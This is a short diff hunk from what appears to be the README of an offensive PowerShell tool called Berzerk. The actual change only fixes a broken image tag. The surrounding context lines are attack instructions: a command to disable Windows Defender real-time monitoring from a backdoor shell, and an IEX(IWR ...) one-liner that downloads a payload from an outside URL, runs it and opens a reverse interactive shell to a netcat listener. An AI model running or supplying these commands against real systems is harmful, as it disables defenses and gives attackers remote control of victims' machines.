@@ -35,6 +35,6 @@ For spawning an interactive shell we'll use the payload `berzerker.ps1` which is
 * In the backdoor shell execute the following command to turn off windows defender `Set-MpPreference -DisableRealtimeMonitoring $true`. This will turn the windows defender off while we setup our next payload.
 
 * Now execute the following command `IEX(IWR https://raw.githubusercontent.com/anonymous300502/Berzerk/main/berzerker.ps1 -UseBasicParsing); Invoke-dopeboiShell IP PORT`. This will download the payload and run it and you'll receive an interactive shell in your terminal where netcat was listening.
-<br><img src = "https://github.com/anonymous300502/Berzerk/blob/main/Sample_berzerk_photos/invoking_new_payload.png" width = "10![INTERACTIVE SHELL ](https://github.com/anonymous300502/Berzerk/blob/main/Sample_berzerk_photos/interactive_shell.png)00"><br>
+<br><img src = "https://github.com/anonymous300502/Berzerk/blob/main/Sample_berzerk_photos/invoking_new_payload.png" width = "1000"><br>
 
 	
